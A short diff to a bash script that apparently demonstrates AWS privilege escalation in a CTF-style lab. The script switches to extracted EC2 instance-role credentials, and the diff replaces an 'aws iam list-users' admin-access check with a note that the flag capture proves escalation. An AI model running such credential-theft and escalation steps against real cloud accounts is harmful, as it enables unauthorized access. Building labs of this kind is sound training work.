@@ -342,18 +342,8 @@ NEW_IDENTITY=$(aws sts get-caller-identity --query 'Arn' --output text)
 echo "New identity: $NEW_IDENTITY"
 echo -e "${GREEN}✓ Now using extracted EC2 instance role credentials${NC}\n"
 
-# [EXPLOIT] Step 11: Verify admin access
-echo -e "${YELLOW}Step 11: Verifying administrator access${NC}"
-echo "Attempting to list IAM users..."
-
-show_attack_cmd "Attacker" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    exit 1
-fi
+# [EXPLOIT] Step 11: Escalation is proven by the CTF flag capture step
+echo -e "${YELLOW}Step 11: Escalation is proven by the CTF flag capture step${NC}"
 echo ""
 
 # [EXPLOIT] Step 12: Capture the CTF flag
